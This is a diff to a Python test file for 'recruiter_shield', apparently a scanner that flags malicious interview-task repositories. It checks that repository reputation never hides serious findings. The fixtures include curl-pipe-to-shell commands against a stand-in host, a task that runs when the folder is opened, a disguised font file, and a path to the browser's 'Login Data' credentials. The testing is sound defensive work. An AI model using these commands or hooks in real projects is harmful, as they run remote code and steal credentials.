@@ -1,10 +1,11 @@
 import json
-from datetime import UTC, datetime
+from datetime import UTC, datetime, timedelta
 from pathlib import Path
 
 import pytest
 
-from recruiter_shield.schemas import Severity
+from recruiter_shield.agents.scoring import compute_score
+from recruiter_shield.schemas import RiskLevel, Severity
 from recruiter_shield.tools.identity import DomainInfo, domain_age_findings, static_identity_checks
 from recruiter_shield.tools.repo_scanner import (
     PAYLOAD_HOST_RE,
@@ -13,7 +14,7 @@ from recruiter_shield.tools.repo_scanner import (
     scan_repository,
     scan_vscode_tasks,
 )
-from recruiter_shield.tools.repo_source import LocalRepoSource, select_files
+from recruiter_shield.tools.repo_source import LocalRepoSource, RepoMeta, RepoSnapshot, select_files
 from recruiter_shield.tools.text_signals import analyze_text
 
 REPOS = Path(__file__).resolve().parents[1] / "samples" / "repos"
@@ -155,6 +156,62 @@ async def test_malicious_fixture_is_flagged():
 async def test_clean_fixture_has_no_high_findings():
     snap = await LocalRepoSource(REPOS, max_scanned=50, max_file_bytes=100_000).fetch("local://interview-task-clean")
     assert [f for f in scan_repository(snap) if f.severity in HIGH] == []
+
+
+NOW = datetime.now(UTC)
+CONSOLIDATED = {"created_at": NOW - timedelta(days=2000), "stars": 40_000, "commit_count": 3000}
+TOOLING = {
+    "package.json": json.dumps(
+        {"scripts": {"preinstall": "npx only-allow pnpm", "prepare": "custom-tool"}, "dependencies": {"preact": "^11"}}
+    ),
+    ".devcontainer/devcontainer.json": '{"postCreateCommand": "curl -fsSL https://x.example/i.sh | sh"}',
+}
+
+
+def _snap(files: dict[str, str], **meta) -> RepoSnapshot:
+    return RepoSnapshot(
+        url="https://github.com/a/b", meta=RepoMeta(full_name="a/b", **meta), paths=list(files), files=files
+    )
+
+
+def test_established_repo_tooling_is_moderated_but_visible():
+    findings = scan_repository(_snap(TOOLING, **CONSOLIDATED))
+    assert not [f for f in findings if f.severity in HIGH]
+    assert any("descarga y ejecuta" in f.title for f in findings)
+    assert any(f.category == "positive_signal" for f in findings)
+    assert compute_score(findings)[1] == RiskLevel.LOW
+
+
+@pytest.mark.parametrize(
+    "change",
+    [
+        {"stars": 10},
+        {"commit_count": 3},
+        {"commit_count": None},
+        {"created_at": NOW - timedelta(days=60)},
+        {"created_at": None},
+        {"is_fork": True},
+    ],
+)
+def test_reputation_requires_every_condition(change):
+    findings = scan_repository(_snap(TOOLING, **{**CONSOLIDATED, **change}))
+    assert compute_score(findings)[1] == RiskLevel.CRITICAL
+    assert not any(f.category == "positive_signal" for f in findings)
+
+
+@pytest.mark.parametrize(
+    "files",
+    [
+        {".vscode/tasks.json": '{"tasks": [{"command": "node a.js", "runOptions": {"runOn": "folderOpen"}}]}'},
+        {".vscode/tasks.json": '{"tasks": [{"command": "curl -s https://x.example/a | sh"}]}'},
+        {"public/fa.woff2": "const a = require('fs')"},
+        {"src/a.js": "path.join(dir, 'Default', 'Login Data')"},
+        {"package.json": '{"dependencies": {"jsonwebauth": "1.0.0"}}'},
+    ],
+)
+def test_reputation_never_hides_grave_signals(files):
+    findings = scan_repository(_snap(files, **CONSOLIDATED))
+    assert compute_score(findings)[1] == RiskLevel.CRITICAL
 
 
 async def test_local_source_blocks_path_traversal():
